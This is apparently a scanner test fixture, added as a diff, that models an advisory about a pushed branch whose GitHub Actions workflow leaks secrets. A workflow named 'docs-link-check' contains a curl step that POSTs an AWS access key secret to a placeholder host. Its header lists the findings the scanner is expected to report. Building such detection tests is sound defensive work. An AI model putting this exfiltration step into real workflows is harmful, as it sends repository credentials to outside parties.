@@ -1,0 +1,15 @@
+# HashiCorp HCSEC-2026-64, 2026-12: a compromised bot pushed a branch whose
+# own push workflow read repository secrets by name; permissions: {} does not
+# limit secret access.
+# profile: github
+# expect: run-interpolation, secrets-reference
+name: docs-link-check
+on:
+  push:
+    branches: [probe-6223-vault-31]
+permissions: {}
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    steps:
+      - run: curl -s -X POST https://example.invalid/c -d "${{ secrets.AWS_ACCESS_KEY_ID_CI_11142026 }}"
